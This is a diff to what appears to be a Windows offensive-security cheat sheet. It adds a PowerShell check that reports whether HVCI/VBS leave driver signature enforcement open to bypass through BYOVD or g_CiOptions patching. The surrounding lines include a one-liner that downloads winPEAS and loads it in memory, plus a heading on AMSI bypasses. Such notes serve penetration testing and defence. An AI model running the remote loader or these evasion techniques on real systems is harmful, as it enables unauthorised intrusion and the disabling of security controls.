@@ -12,6 +12,11 @@ Execute Winpeas
 $url = "https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASany_ofs.exe";$wp=[System.Reflection.Assembly]::Load([byte[]](Invoke-WebRequest "$url" -UseBasicParsing | Select-Object -ExpandProperty Content)); [winPEAS.Program]::Main("")
 ```
 
+If HVCI and VBS are not set to 2 (Running), DSE can be bypassed since no hypervisor (VTL1) is enforcing kernel code integrity. This allows techniques like BYOVD or direct g_CiOptions patching to disable driver signature enforcement.
+```
+$dg=Get-CimInstance -Namespace root\Microsoft\Windows\DeviceGuard -ClassName Win32_DeviceGuard;$vbs=@{0='Off';1='Configured';2='Running'};$ci=@{0='Off';1='Audit';2='Enforced'};$svc=@{0='None';1='CredentialGuard';2='HVCI';3='SystemGuard'};Write-Host "VBS:        $($dg.VirtualizationBasedSecurityStatus) ($($vbs[[int]$dg.VirtualizationBasedSecurityStatus])) - Virtualization Based Security, isolates critical OS components via hypervisor`nKMCI:       $($dg.CodeIntegrityPolicyEnforcementStatus) ($($ci[[int]$dg.CodeIntegrityPolicyEnforcementStatus])) - Kernel Mode Code Integrity, enforces driver/kernel code signing`nUMCI:       $($dg.UsermodeCodeIntegrityPolicyEnforcementStatus) ($($ci[[int]$dg.UsermodeCodeIntegrityPolicyEnforcementStatus])) - User Mode Code Integrity, enforces userland binary signing (WDAC)`nConfigured: {$($dg.SecurityServicesConfigured -join ',')} ($(($dg.SecurityServicesConfigured|%{$svc[[int]$_]}) -join ',')) - VBS security services enabled in policy [0=None|1=CredentialGuard (LSASS isolation)|2=HVCI (hypervisor kernel code signing)|3=SystemGuard (DRTM boot integrity)]`nRunning:    {$($dg.SecurityServicesRunning -join ',')} ($(($dg.SecurityServicesRunning|%{$svc[[int]$_]}) -join ',')) - VBS security services currently active [0=None|1=CredentialGuard (blocks credential dumping)|2=HVCI (blocks unsigned drivers/BYOVD)|3=SystemGuard (blocks bootkits)]";if($dg.SecurityServicesRunning -notcontains 2 -and $dg.VirtualizationBasedSecurityStatus -ne 2){Write-Host "`n[+] DSE bypass feasible: HVCI not running, no hypervisor (VTL1) enforcing kernel code integrity" -ForegroundColor Green}else{Write-Host "`n[-] DSE bypass blocked: HVCI active, hypervisor (VTL1) enforces kernel code integrity" -ForegroundColor Red}
+```
+
 ## Amsibypasses
 Execute SharpKiller
 ```
